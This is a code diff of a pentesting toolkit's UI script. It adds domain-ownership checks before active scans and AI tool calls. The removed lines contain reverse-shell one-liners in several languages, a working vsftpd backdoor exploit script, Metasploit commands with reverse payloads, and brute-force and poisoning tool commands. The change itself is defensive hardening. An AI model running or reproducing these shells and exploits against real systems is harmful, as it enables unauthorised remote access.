@@ -70,55 +70,85 @@ const page = $("#page");
 function targetVal() { const t = $("#target"); return ((t && t.value) || "").trim(); }
 function subTarget(cmd) { return cmd.replace(/\{target\}/g, targetVal() || "target"); }
 
-// Scope authorization (DA-009): the main process refuses any active action
-// (scan/fuzz/subdomains/tls/http) that lacks an authorization record. This is a
-// convenience in front of that gate: if the target is not already in scope, show
-// an in-app authorization form (never a native dialog) so the operator can record
-// the attesting party + time window before the tool runs. The executor still
-// enforces regardless of this UI. Resolves true if authorized, false if declined.
-async function ensureScope(kind, rawTarget) {
-  const target = String(rawTarget || "").trim();
-  if (!target) return false;
-  try { const pre = await S.scopeCheck(kind, target); if (pre && pre.allowed) return true; } catch (_) {}
+// Proof of ownership. The main process refuses an active probe (port scan, directory
+// fuzz) of anything but this machine, its own VMs and containers, or a domain the user
+// proved they own with a DNS TXT record or a /.well-known file (lib/ownership.js). This
+// is the in-app front of that gate: check first, and when the target is refused show the
+// reason and the steps to prove ownership, with a Verify button (never a native dialog).
+// Everything inserted is escaped; buttons are wired with properties, not inline handlers.
+function ownStepsHtml(howTo) {
+  if (!howTo || !howTo.ok) return "";
+  const row = (label, val) => `<div class="own-row"><span class="own-k">${esc(label)}</span><code class="own-v">${esc(val)}</code><button class="btn ghost sm own-copy" data-cp="${esc(val)}">Copy</button></div>`;
+  return `<div class="own-steps">
+    <p class="own-lead">Prove you own <b>${esc(howTo.domain)}</b> in one of two ways, then press Verify.</p>
+    <div class="own-way"><div class="own-h">1. DNS TXT record <span class="muted">covers ${esc(howTo.domain)} and its subdomains</span></div>${row("Name", howTo.dns.name)}${row("Value", howTo.dns.value)}</div>
+    <div class="own-way"><div class="own-h">2. File <span class="muted">this host only</span></div>${row("URL", howTo.file.url)}${row("Content", howTo.file.content)}</div>
+  </div>`;
+}
+function wireOwnCopy(root) {
+  root.addEventListener("click", (e) => {
+    const b = e.target.closest(".own-copy"); if (!b) return;
+    navigator.clipboard?.writeText(b.dataset.cp).then(() => { b.textContent = "Copied"; setTimeout(() => (b.textContent = "Copy"), 1200); }).catch(() => _toast("Copy failed"));
+  });
+}
+// The refusal panel. Resolves true when the user verifies ownership and the target is now allowed.
+function showOwnRefusal(target, r, what) {
   return new Promise((resolve) => {
-    const now = new Date();
-    const wk = new Date(now.getTime() + 7 * 864e5);
-    const iso = (d) => d.toISOString().slice(0, 16); // for datetime-local
+    const howTo = r && r.howTo && r.howTo.ok ? r.howTo : null;
     const ov = document.createElement("div");
-    ov.className = "pal"; // reuse the palette overlay styling (dimmed backdrop)
+    ov.className = "pal"; // the palette overlay styling (dimmed backdrop)
     ov.innerHTML = `
-      <div class="pal-box" style="max-width:520px;padding:18px">
-        <h2 style="margin:0 0 4px">Authorize ${esc(kind)} on ${esc(target)}</h2>
-        <p class="muted" style="font-size:.82rem;margin:0 0 12px">Active actions require a recorded authorization: the target, the activity class, a time window, and an attesting party. This is written to the tamper-evident governance log. Only authorize targets you own or are explicitly permitted to test.</p>
-        <label class="pb-f"><span>Attesting party</span><input class="in" id="sc-by" placeholder="name / ticket / engagement ref" spellcheck="false"></label>
-        <div style="display:flex;gap:8px;margin-top:8px">
-          <label class="pb-f" style="flex:1"><span>From</span><input class="in" id="sc-from" type="datetime-local" value="${iso(now)}"></label>
-          <label class="pb-f" style="flex:1"><span>To</span><input class="in" id="sc-to" type="datetime-local" value="${iso(wk)}"></label>
-        </div>
-        <label class="pb-f" style="margin-top:8px"><span>Note (optional)</span><input class="in" id="sc-note" placeholder="scope notes" spellcheck="false"></label>
-        <div id="sc-err" style="color:var(--bad);font-size:.8rem;min-height:1em;margin-top:8px"></div>
-        <div class="btns" style="margin-top:12px;display:flex;gap:8px;justify-content:flex-end">
-          <button class="btn ghost sm" id="sc-cancel">Cancel</button>
-          <button class="btn sm" id="sc-ok">Authorize</button>
+      <div class="pal-box own-box">
+        <h2 class="own-title">${esc(what || "Scan")} refused: ${esc(target)}</h2>
+        <p class="own-reason">${esc((r && r.reason) || "This target is not allowed.")}</p>
+        ${howTo ? ownStepsHtml(howTo) : `<p class="muted own-lead">Active scans run only against this machine, its own VMs and containers, or a domain you have verified in Settings.</p>`}
+        <div class="own-msg" id="own-msg"></div>
+        <div class="own-btns">
+          <button class="btn ghost sm" id="own-close">Close</button>
+          ${howTo ? `<button class="btn sm" id="own-verify">Verify</button>` : ""}
         </div>
       </div>`;
     document.body.appendChild(ov);
+    wireOwnCopy(ov);
     const close = (v) => { ov.remove(); resolve(v); };
     ov.addEventListener("click", (e) => { if (e.target === ov) close(false); });
-    $("#sc-cancel", ov).onclick = () => close(false);
-    $("#sc-by", ov).focus();
-    $("#sc-ok", ov).onclick = async () => {
-      const attestedBy = $("#sc-by", ov).value.trim();
-      const from = $("#sc-from", ov).value, to = $("#sc-to", ov).value;
-      const err = $("#sc-err", ov);
-      if (!attestedBy) { err.textContent = "An attesting party is required."; return; }
-      const cls = "active"; // every kind routed through ensureScope is an active capability
-      let r; try {
-        r = await S.scopeAuthorize({ targets: [target], activityClasses: [cls], from: new Date(from).toISOString(), to: new Date(to).toISOString(), attestedBy, note: $("#sc-note", ov).value.trim() });
-      } catch (e) { err.textContent = String((e && e.message) || e); return; }
-      if (r && r.ok) close(true); else err.textContent = (r && r.error) || "Could not record authorization.";
+    $("#own-close", ov).onclick = () => close(false);
+    const vb = $("#own-verify", ov);
+    if (vb) vb.onclick = async () => {
+      const msg = $("#own-msg", ov);
+      vb.disabled = true; msg.className = "own-msg"; msg.textContent = "Checking DNS and the file...";
+      let v; try { v = await S.ownershipVerify(howTo.domain); } catch (e) { v = { ok: false, reason: String((e && e.message) || e) }; }
+      if (v && v.ok) {
+        let again; try { again = await S.ownershipCheck(target); } catch (_) { again = null; }
+        if (again && again.allow) { _toast("Verified " + howTo.domain); close(true); return; }
+        msg.className = "own-msg bad"; msg.textContent = (again && again.reason) || "Verified, but this target is still not covered.";
+      } else { msg.className = "own-msg bad"; msg.textContent = (v && v.reason) || "No proof found yet. DNS changes can take a few minutes."; }
+      vb.disabled = false;
     };
   });
+}
+// Resolves true if `target` may be actively probed (now, or after the user verifies it).
+async function ensureOwned(rawTarget, what) {
+  const target = String(rawTarget || "").trim();
+  if (!target) return false;
+  let r; try { r = await S.ownershipCheck(target); } catch (e) { r = { allow: false, reason: String((e && e.message) || e) }; }
+  if (r && r.allow) return true;
+  return showOwnRefusal(target, r || {}, what);
+}
+// Hosts an AI tool call names (lib/scope/hosts.js) that are not this machine and not a
+// verified domain. Both assistants ask the user before such a call, in every permission
+// mode. Fails closed: if the host finder did not load, every call asks.
+async function foreignHosts(name, args) {
+  const H = window.DarknodeScope;
+  if (!H || typeof H.hostsInToolCall !== "function") return ["(host check unavailable)"];
+  let hosts; try { hosts = H.hostsInToolCall(name, args); } catch (_) { return ["(host check failed)"]; }
+  const out = [];
+  for (const h of hosts.slice(0, 24)) {
+    let r; try { r = await S.ownershipCheck(h); } catch (_) { r = null; }
+    if (!r || !r.allow) out.push(h);
+  }
+  if (hosts.length > 24) out.push("+" + (hosts.length - 24) + " more");
+  return out;
 }
 // Minimal markdown -> HTML: fenced code (with copy), real <ul>/<ol> lists,
 // paragraphs, inline code and bold. Lists render as proper list elements the
@@ -151,7 +181,7 @@ if (S.onApiToken) S.onApiToken((d) => { if (_ollamaTokenCb) _ollamaTokenCb(d); }
 if (S.onDaiToken) S.onDaiToken((d) => { if (_ollamaTokenCb) _ollamaTokenCb(d); });
 
 // AI engine router — the Assistant runs on either the local Ollama model (default,
-// private) or Claude (Anthropic, stronger for offensive-security work). Selected in
+// private) or Claude (Anthropic, a hosted model). Selected in
 // the Assistant settings. Streaming shape { ok, message:{content}, usage? } is the
 // same for both; chat() normalizes Claude into Ollama's { ok, data:{message} } shape
 // so the existing planner/verify/compact call sites need no result-shape changes.
@@ -215,8 +245,6 @@ function costOf(model, inTok, outTok) { const m = String(model || "").toLowerCas
 function ledgerFrom(r, model, extra) { const api = AI.isApi(), claude = AI.isClaude(); const u = (r && r.usage) || {}; logUsage(Object.assign({ engine: api ? "api" : claude ? "claude" : "ollama", model: model || (api ? (AI.apiModel() || "api") : claude ? "claude" : "local"), inTok: u.inTok || 0, outTok: u.outTok || 0, cost: (api || claude) ? costOf(model, u.inTok || 0, u.outTok || 0) : 0 }, extra || {})); }
 
 // Tool auto-install progress listener (set per install run).
-let _toolInstallCb = null;
-if (S.onToolInstallData) S.onToolInstallData((d) => { if (_toolInstallCb) _toolInstallCb(d); });
 
 // VM console state: the screendump refresh timer must be cleared on navigation.
 let vmConsoleTimer = null, curConsoleId = null;
@@ -303,6 +331,14 @@ const PLAYBOOKS = [
   { id: "osint", name: "Subdomains & OSINT", desc: "Passive subdomains + live hosts + emails.", steps: [["subfinder", "subfinder -d {target} -silent"], ["httpx", "subfinder -d {target} -silent | httpx -title -status-code -silent"], ["theHarvester", "theHarvester -d {target} -b bing"]] },
 ];
 function playbookCmd(pb) { return pb.steps.map(([l, c]) => `echo; echo '===== ${l} ====='; ${subTarget(c)}`).join(" ; "); }
+// A playbook chains scans, so it runs only against this machine or a verified domain.
+async function runPlaybook(pb) {
+  if (!pb) return;
+  const t = targetVal();
+  if (!t) { _toast("Set a target in the bar first"); const tb = $("#target"); if (tb) tb.focus(); return; }
+  if (!await ensureOwned(t, "Playbook")) return;
+  go("runner", { cmd: wrapSave(playbookCmd(pb), "recon-" + pb.id) });
+}
 
 // ---- streamed command runner (routes output by id) ----
 let RID = 0;
@@ -360,97 +396,6 @@ try {
 // Native tools window of the web shell: follow the Deck's theme (not saved as a preference).
 try { const follow = (t) => document.documentElement.setAttribute("data-theme", t); if (S.deckTheme) follow(S.deckTheme); if (S.onDeckTheme) S.onDeckTheme(follow); } catch (_) {}
 
-// ---- catalogs ----
-// {target} is substituted with the target-bar value at run time.
-const TOOLS = [
-  { id: "nmap", name: "Nmap", cat: "Recon", desc: "Port & service scanner", install: "sudo apt install -y nmap", run: "nmap -sV -sC -oN nmap.txt {target}" },
-  { id: "masscan", name: "masscan", cat: "Recon", desc: "Mass port scanner", install: "sudo apt install -y masscan", run: "sudo masscan -p1-65535 --rate 1000 {target}" },
-  { id: "rustscan", name: "RustScan", cat: "Recon", desc: "Fast port scanner", install: "sudo apt install -y rustscan", run: "rustscan -a {target} -- -sV" },
-  { id: "whois", name: "whois", cat: "Recon", desc: "Domain / IP whois", install: "sudo apt install -y whois", run: "whois {target}" },
-  { id: "dig", name: "dig", cat: "Recon", desc: "DNS lookups", install: "sudo apt install -y dnsutils", run: "dig {target} ANY +noall +answer" },
-  { id: "dnsrecon", name: "dnsrecon", cat: "Recon", desc: "DNS enumeration", install: "sudo apt install -y dnsrecon", run: "dnsrecon -d {target}" },
-  { id: "subfinder", name: "subfinder", cat: "Recon", desc: "Subdomain discovery", install: "go install github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest", run: "subfinder -d {target} -silent" },
-  { id: "amass", name: "amass", cat: "Recon", desc: "Attack-surface mapping", install: "sudo apt install -y amass", run: "amass enum -passive -d {target}" },
-  { id: "theharvester", name: "theHarvester", cat: "Recon", desc: "OSINT emails/hosts", install: "sudo apt install -y theharvester", run: "theHarvester -d {target} -b bing" },
-  { id: "httpx", name: "httpx", cat: "Recon", desc: "HTTP probing", install: "go install github.com/projectdiscovery/httpx/cmd/httpx@latest", run: "echo {target} | httpx -title -status-code -tech-detect" },
-  { id: "enum4linux", name: "enum4linux", cat: "Recon", desc: "SMB enumeration", install: "sudo apt install -y enum4linux", run: "enum4linux -a {target}" },
-  { id: "curl", name: "curl", cat: "Web", desc: "HTTP client", install: "sudo apt install -y curl", run: "curl -sI https://{target}" },
-  { id: "whatweb", name: "WhatWeb", cat: "Web", desc: "Tech fingerprint", install: "sudo apt install -y whatweb", run: "whatweb https://{target}" },
-  { id: "wafw00f", name: "wafw00f", cat: "Web", desc: "WAF fingerprint", install: "sudo apt install -y wafw00f", run: "wafw00f https://{target}" },
-  { id: "nikto", name: "Nikto", cat: "Web", desc: "Web server scanner", install: "sudo apt install -y nikto", run: "nikto -h https://{target}" },
-  { id: "gobuster", name: "gobuster", cat: "Web", desc: "Directory brute-force", install: "sudo apt install -y gobuster", run: "gobuster dir -u https://{target} -w /usr/share/wordlists/dirb/common.txt" },
-  { id: "ffuf", name: "ffuf", cat: "Web", desc: "Web fuzzer", install: "sudo apt install -y ffuf", run: "ffuf -u https://{target}/FUZZ -w /usr/share/wordlists/dirb/common.txt" },
-  { id: "feroxbuster", name: "feroxbuster", cat: "Web", desc: "Content discovery", install: "sudo apt install -y feroxbuster", run: "feroxbuster -u https://{target}" },
-  { id: "nuclei", name: "nuclei", cat: "Web", desc: "Template vuln scanner", install: "go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest", run: "nuclei -u https://{target}" },
-  { id: "sqlmap", name: "sqlmap", cat: "Web", desc: "SQLi automation", install: "sudo apt install -y sqlmap", run: 'sqlmap -u "https://{target}/?id=1" --batch --dbs' },
-  { id: "dalfox", name: "Dalfox", cat: "Web", desc: "XSS scanner", install: "go install github.com/hahwul/dalfox/v2@latest", run: "dalfox url https://{target}/?q=test" },
-  { id: "wpscan", name: "WPScan", cat: "Web", desc: "WordPress scanner", install: "sudo apt install -y wpscan", run: "wpscan --url https://{target} --enumerate u,vp" },
-  { id: "ping", name: "ping", cat: "Network", desc: "ICMP echo", install: "(built-in)", run: "ping -c 4 {target}" },
-  { id: "traceroute", name: "traceroute", cat: "Network", desc: "Route tracing", install: "sudo apt install -y traceroute", run: "traceroute {target}" },
-  { id: "ss", name: "ss", cat: "Network", desc: "Sockets & open ports", install: "(built-in)", run: "ss -tulpn" },
-  { id: "smbclient", name: "smbclient", cat: "Network", desc: "SMB share listing", install: "sudo apt install -y smbclient", run: "smbclient -L //{target} -N" },
-  { id: "hydra", name: "hydra", cat: "Passwords", desc: "Login brute-forcer", install: "sudo apt install -y hydra", run: "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt {target} ssh" },
-  { id: "medusa", name: "medusa", cat: "Passwords", desc: "Parallel brute-forcer", install: "sudo apt install -y medusa", run: "medusa -h {target} -U users.txt -P rockyou.txt -M ssh" },
-  { id: "crackmapexec", name: "CrackMapExec", cat: "Passwords", desc: "AD / SMB sweep", install: "pipx install crackmapexec", run: "crackmapexec smb {target}" },
-  { id: "hashcat", name: "hashcat", cat: "Passwords", desc: "GPU hash cracking", install: "sudo apt install -y hashcat", run: "hashcat -m 0 hash.txt /usr/share/wordlists/rockyou.txt" },
-  { id: "john", name: "John the Ripper", cat: "Passwords", desc: "Password cracker", install: "sudo apt install -y john", run: "john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt" },
-  { id: "metasploit", name: "Metasploit", cat: "Exploitation", desc: "Exploit framework", install: "sudo apt install -y metasploit-framework", run: "msfconsole -q" },
-  { id: "searchsploit", name: "searchsploit", cat: "Exploitation", desc: "Exploit-DB search", install: "sudo apt install -y exploitdb", run: "searchsploit {target}" },
-  { id: "impacket", name: "impacket", cat: "Post-ex", desc: "Windows / AD tooling", install: "pipx install impacket", run: "impacket-secretsdump -h" },
-  { id: "linpeas", name: "LinPEAS", cat: "Post-ex", desc: "Linux privesc audit", install: "curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh -o linpeas.sh", run: "bash linpeas.sh" },
-  { id: "tcpdump", name: "tcpdump", cat: "Sniffing", desc: "CLI packet capture", install: "sudo apt install -y tcpdump", run: "sudo tcpdump -i any host {target}" },
-  { id: "exiftool", name: "ExifTool", cat: "Forensics", desc: "File metadata", install: "sudo apt install -y libimage-exiftool-perl", run: "exiftool /path/to/file" },
-  { id: "binwalk", name: "binwalk", cat: "Forensics", desc: "File carving", install: "sudo apt install -y binwalk", run: "binwalk -e /path/to/firmware.bin" },
-  { id: "foremost", name: "foremost", cat: "Forensics", desc: "Recover files by header", install: "sudo apt install -y foremost", run: "foremost -i image.dd -o out" },
-  { id: "steghide", name: "steghide", cat: "Forensics", desc: "Hide/extract data in images", install: "sudo apt install -y steghide", run: "steghide extract -sf image.jpg" },
-  { id: "volatility3", name: "Volatility 3", cat: "Forensics", desc: "Memory forensics", install: "pipx install volatility3", run: "vol -f memory.dmp windows.info" },
-  // Wireless
-  { id: "aircrack", name: "Aircrack-ng", cat: "Wireless", desc: "WEP/WPA cracking suite", install: "sudo apt install -y aircrack-ng", run: "sudo airmon-ng start wlan0" },
-  { id: "wifite", name: "Wifite2", cat: "Wireless", desc: "Automated wireless auditor", install: "sudo apt install -y wifite", run: "sudo wifite" },
-  { id: "reaver", name: "Reaver", cat: "Wireless", desc: "WPS PIN attack", install: "sudo apt install -y reaver", run: "sudo reaver -i wlan0mon -b BSSID -vv" },
-  { id: "hcxdumptool", name: "hcxdumptool", cat: "Wireless", desc: "Capture PMKID / handshakes", install: "sudo apt install -y hcxdumptool", run: "sudo hcxdumptool -i wlan0mon -o dump.pcapng" },
-  { id: "kismet", name: "Kismet", cat: "Wireless", desc: "Wireless detector / sniffer", install: "sudo apt install -y kismet", run: "sudo kismet" },
-  // Reversing
-  { id: "radare2", name: "radare2", cat: "Reversing", desc: "Reverse-engineering framework", install: "sudo apt install -y radare2", run: "r2 -A /path/to/binary" },
-  { id: "ghidra", name: "Ghidra", cat: "Reversing", desc: "NSA SRE suite (GUI)", install: "sudo apt install -y ghidra", run: "ghidra" },
-  { id: "gdb", name: "GDB", cat: "Reversing", desc: "GNU debugger", install: "sudo apt install -y gdb", run: "gdb /path/to/binary" },
-  { id: "ltrace", name: "ltrace", cat: "Reversing", desc: "Trace library calls", install: "sudo apt install -y ltrace", run: "ltrace ./binary" },
-  { id: "apktool", name: "Apktool", cat: "Reversing", desc: "Decode / rebuild APKs", install: "sudo apt install -y apktool", run: "apktool d app.apk" },
-  { id: "jadx", name: "jadx", cat: "Reversing", desc: "Android DEX to Java", install: "sudo apt install -y jadx", run: "jadx -d out app.apk" },
-  // Mobile
-  { id: "frida", name: "Frida", cat: "Mobile", desc: "Dynamic instrumentation", install: "pipx install frida-tools", run: "frida-ps -U" },
-  { id: "objection", name: "Objection", cat: "Mobile", desc: "Runtime mobile exploration", install: "pipx install objection", run: "objection -g PACKAGE explore" },
-  // OSINT
-  { id: "sherlock", name: "Sherlock", cat: "OSINT", desc: "Find usernames across sites", install: "pipx install sherlock-project", run: "sherlock {target}" },
-  { id: "holehe", name: "holehe", cat: "OSINT", desc: "Find accounts by email", install: "pipx install holehe", run: "holehe {target}" },
-  { id: "sublist3r", name: "Sublist3r", cat: "OSINT", desc: "Subdomain OSINT", install: "pipx install sublist3r", run: "sublist3r -d {target}" },
-  { id: "spiderfoot", name: "SpiderFoot", cat: "OSINT", desc: "OSINT automation (web UI)", install: "pipx install spiderfoot", run: "sf -l 127.0.0.1:5001" },
-  // AD / post-ex
-  { id: "nxc", name: "NetExec", cat: "Post-ex", desc: "Network exec (CME successor)", install: "pipx install netexec", run: "nxc smb {target}" },
-  { id: "evilwinrm", name: "Evil-WinRM", cat: "Post-ex", desc: "WinRM shell", install: "sudo gem install evil-winrm", run: "evil-winrm -i {target} -u USER -p PASS" },
-  { id: "responder", name: "Responder", cat: "Post-ex", desc: "LLMNR / NBT-NS poisoner", install: "sudo apt install -y responder", run: "sudo responder -I eth0" },
-  { id: "bloodhound", name: "BloodHound", cat: "Post-ex", desc: "AD attack-path mapping", install: "pipx install bloodhound-ce", run: "bloodhound-python -d DOMAIN -u USER -p PASS -c all -ns {target}" },
-  // Web / exploitation
-  { id: "commix", name: "Commix", cat: "Exploitation", desc: "Command-injection exploiter", install: "sudo apt install -y commix", run: "commix -u 'https://{target}/?x=1'" },
-  // Recon (modern ProjectDiscovery + classics)
-  { id: "naabu", name: "naabu", cat: "Recon", desc: "Fast port scanner", install: "go install github.com/projectdiscovery/naabu/v2/cmd/naabu@latest", run: "naabu -host {target}" },
-  { id: "dnsx", name: "dnsx", cat: "Recon", desc: "Fast DNS toolkit", install: "go install github.com/projectdiscovery/dnsx/cmd/dnsx@latest", run: "echo {target} | dnsx -a -resp" },
-  { id: "katana", name: "katana", cat: "Recon", desc: "Web crawler / spider", install: "go install github.com/projectdiscovery/katana/cmd/katana@latest", run: "katana -u https://{target}" },
-  { id: "fierce", name: "fierce", cat: "Recon", desc: "DNS recon & zone transfer", install: "sudo apt install -y fierce", run: "fierce --domain {target}" },
-  { id: "netdiscover", name: "netdiscover", cat: "Recon", desc: "ARP host discovery", install: "sudo apt install -y netdiscover", run: "sudo netdiscover -r 192.168.1.0/24" },
-  // Web
-  { id: "dirsearch", name: "dirsearch", cat: "Web", desc: "Content brute-forcer", install: "pipx install dirsearch", run: "dirsearch -u https://{target}" },
-  { id: "arjun", name: "Arjun", cat: "Web", desc: "HTTP param discovery", install: "pipx install arjun", run: "arjun -u https://{target}" },
-  { id: "xsstrike", name: "XSStrike", cat: "Web", desc: "Advanced XSS scanner", install: "pipx install xsstrike", run: "xsstrike -u 'https://{target}/?q=1'" },
-  { id: "sslscan", name: "sslscan", cat: "Web", desc: "TLS/SSL config scanner", install: "sudo apt install -y sslscan", run: "sslscan {target}" },
-  { id: "testssl", name: "testssl.sh", cat: "Web", desc: "Deep TLS testing", install: "sudo apt install -y testssl.sh", run: "testssl {target}" },
-  // Pivoting / post-ex
-  { id: "chisel", name: "chisel", cat: "Post-ex", desc: "TCP/UDP tunnel over HTTP", install: "go install github.com/jpillora/chisel@latest", run: "chisel server -p 8080 --reverse" },
-  { id: "ligolo", name: "Ligolo-ng", cat: "Post-ex", desc: "Reverse tunneling / pivoting", install: "go install github.com/nicocha30/ligolo-ng/cmd/proxy@latest", run: "ligolo-ng-proxy -selfcert" },
-  // Sniffing / network
-  { id: "bettercap", name: "bettercap", cat: "Sniffing", desc: "MITM / network attack framework", install: "sudo apt install -y bettercap", run: "sudo bettercap -iface eth0" },
-  { id: "proxychains", name: "proxychains", cat: "Network", desc: "Route tools through proxies", install: "sudo apt install -y proxychains4", run: "proxychains4 nmap -sT {target}" },
-];
 const enc = new TextEncoder();
 
 // ---- pure offline tool helpers (mirror lib/toolkit/* in darknode-cli and the web
@@ -542,12 +487,6 @@ const BROWSER = {
   url: (r) => io(r, [{ l: "Encode", f: (s) => encodeURIComponent(s) }, { l: "Decode", f: (s) => decodeURIComponent(s) }]),
   hex: (r) => io(r, [{ l: "Text->Hex", f: (s) => [...enc.encode(s)].map((b) => b.toString(16).padStart(2, "0")).join(" ") }, { l: "Hex->Text", f: (s) => { let h = s.trim().replace(/[^0-9a-fA-F]/g, ""); if (h.length % 2) h = h + "0"; return new TextDecoder().decode(new Uint8Array((h.match(/.{2}/g) || []).map((b) => parseInt(b, 16)))); } }]),
   jwt: (r) => io(r, [{ l: "Decode", f: (s) => { const p = s.trim().split("."); if (p.length < 2) throw new Error("not a JWT (need header.payload.signature)"); const d = (x) => JSON.stringify(JSON.parse(decodeURIComponent(escape(atob(x.replace(/-/g, "+").replace(/_/g, "/"))))), null, 2); return "HEADER\n" + d(p[0]) + "\n\nPAYLOAD\n" + d(p[1]); } }]),
-  revshell: (r) => {
-    r.innerHTML = `<div class="row"><input class="f" id="ip" placeholder="listener IP (e.g. 10.0.0.1)"><input class="f" id="port" placeholder="port (e.g. 4444)" style="max-width:140px"></div><div class="btns" id="ls"></div><pre class="out" id="o"></pre>`;
-    const L = { bash: (i, p) => `bash -i >& /dev/tcp/${i}/${p} 0>&1`, python3: (i, p) => `python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("${i}",${p}));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn("/bin/sh")'`, nc: (i, p) => `nc -e /bin/sh ${i} ${p}` };
-    $("#ls", r).innerHTML = Object.keys(L).map((k) => `<button class="btn sm" data-k="${k}">${k}</button>`).join("");
-    $("#ls", r).onclick = (e) => { const b = e.target.closest("[data-k]"); if (b) $("#o", r).textContent = L[b.dataset.k]($("#ip", r).value, $("#port", r).value); };
-  },
   base58: (r) => io(r, [{ l: "Encode", f: (s) => b58encode(s) }, { l: "Decode", f: (s) => b58decode(s.trim()) }]),
   "hex dump": (r) => io(r, [{ l: "Dump", f: (s) => hexdump(s) }]),
   strings: (r) => io(r, [{ l: "Extract (min 4)", f: (s) => extractStrings(s, 4) }, { l: "min 6", f: (s) => extractStrings(s, 6) }, { l: "min 8", f: (s) => extractStrings(s, 8) }]),
@@ -571,51 +510,8 @@ function io(r, ops) {
   $(".btns", r).onclick = async (e) => { const b = e.target.closest("button[data-i]"); if (!b) return; try { out.textContent = await ops[+b.dataset.i].f(inp.value); } catch (err) { out.textContent = "Error: " + err.message; } };
 }
 
-// ---- payload / handler builders ----
-function revshellCmd(lang, ip, port) {
-  ip = ip || "10.0.0.1"; port = port || "4444";
-  const L = {
-    bash: (i, p) => `bash -i >& /dev/tcp/${i}/${p} 0>&1`,
-    python3: (i, p) => `python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("${i}",${p}));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn("/bin/sh")'`,
-    nc: (i, p) => `nc -e /bin/sh ${i} ${p}`,
-    "nc-mkfifo": (i, p) => `rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${i} ${p} >/tmp/f`,
-    php: (i, p) => `php -r '$s=fsockopen("${i}",${p});exec("/bin/sh -i <&3 >&3 2>&3");'`,
-    perl: (i, p) => `perl -e 'use Socket;$i="${i}";$p=${p};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'`,
-    powershell: (i, p) => `powershell -nop -c "$c=New-Object System.Net.Sockets.TCPClient('${i}',${p});$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($n=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$n);$r=(iex $d 2>&1|Out-String);$s.Write(([text.encoding]::ASCII).GetBytes($r),0,$r.Length)}"`,
-  };
-  return (L[lang] || L.bash)(ip, port);
-}
-function builderCard(host, cfg) {
-  const el = document.createElement("div"); el.className = "card";
-  el.innerHTML = `<h3>${esc(cfg.title)}</h3><p class="muted">${esc(cfg.desc)}</p>
-    <div class="pb-fields">${cfg.fields.map((f) => `<label class="pb-f"><span>${esc(f.label)}</span>${f.opts ? `<select data-k="${f.k}">${f.opts.map((o) => `<option>${esc(o)}</option>`).join("")}</select>` : `<input data-k="${f.k}" value="${esc(f.val || "")}" placeholder="${esc(f.ph || "")}" spellcheck="false">`}</label>`).join("")}</div>
-    <pre class="out pb-out"></pre>
-    <div class="btns"><button class="btn sm pb-run">Run in Terminal</button><button class="btn ghost sm pb-copy">Copy</button></div>`;
-  const vals = () => Object.fromEntries([...el.querySelectorAll("[data-k]")].map((i) => [i.dataset.k, i.value.trim()]));
-  const out = $(".pb-out", el);
-  const gen = () => { out.textContent = cfg.build(vals()); return out.textContent; };
-  el.querySelectorAll("[data-k]").forEach((i) => { i.oninput = gen; i.onchange = gen; });
-  $(".pb-run", el).onclick = () => { const c = gen(); if (c) go("runner", { cmd: c }); };
-  $(".pb-copy", el).onclick = (e) => { const c = gen(); navigator.clipboard?.writeText(c).then(() => { e.target.textContent = "copied"; setTimeout(() => (e.target.textContent = "Copy"), 1200); }).catch(() => _toast("Copy failed")); };
-  gen(); host.appendChild(el);
-}
-
 // ---- sections ----
 // Deliberately vulnerable practice targets (Docker). Shared by the lab section + the agent's launch_target tool.
-// Curated attack playbooks for the agent. Each step is a shell command template; {target} is filled from the
-// TARGET bar (or a passed target). run_playbook executes the steps in order so success doesn't depend on model smarts.
-const ATTACK_PLAYBOOKS = [
-  { id: "vsftpd", name: "vsftpd 2.3.4 backdoor", target: "Metasploitable · tcp/21", desc: "Trigger the malicious vsftpd 2.3.4 backdoor to get a root shell.",
-    steps: ["python3 - <<'PY'\nimport socket,time\nt=\"{target}\"\ns=socket.socket();s.settimeout(6);s.connect((t,21));s.recv(1024);s.send(b\"USER x:)\\r\\n\");time.sleep(1);s.send(b\"PASS x\\r\\n\");time.sleep(2)\nb=socket.socket();b.settimeout(6);b.connect((t,6200));b.send(b\"id; uname -a; hostname\\n\");time.sleep(1);print(\"ROOT SHELL on \"+t+\":\\n\"+b.recv(4096).decode(errors=\"ignore\"))\nPY"] },
-  { id: "samba", name: "Samba usermap_script", target: "Metasploitable · tcp/139,445", desc: "Command injection in Samba username map script for a root shell.",
-    steps: ["msfconsole -q -x \"use exploit/multi/samba/usermap_script; set RHOSTS {target}; set LHOST 192.168.56.1; set PAYLOAD cmd/unix/reverse_netcat; run; sleep 2; getuid; exit -y\""] },
-  { id: "unrealircd", name: "UnrealIRCd 3.2.8.1 backdoor", target: "Metasploitable · tcp/6667", desc: "Backdoored UnrealIRCd build allowing remote command execution.",
-    steps: ["msfconsole -q -x \"use exploit/unix/irc/unreal_ircd_3281_backdoor; set RHOSTS {target}; set LHOST 192.168.56.1; set PAYLOAD cmd/unix/reverse; run; sleep 2; getuid; exit -y\""] },
-  { id: "distcc", name: "distccd RCE", target: "Metasploitable · tcp/3632", desc: "Unauthenticated command execution via the distcc daemon.",
-    steps: ["msfconsole -q -x \"use exploit/unix/misc/distcc_exec; set RHOSTS {target}; set CMD id; run; exit -y\""] },
-  { id: "recon", name: "Full recon sweep", target: "any host", desc: "Full TCP service/version scan of the target.",
-    steps: ["nmap -sT -sV -Pn -T4 --top-ports 200 {target}"] },
-];
 const PRACTICE_TARGETS = [
   { id: "dvwa", name: "DVWA", tag: "SQLi · XSS · CSRF · command injection · file upload", port: 4280, cport: 80, image: "vulnerables/web-dvwa",
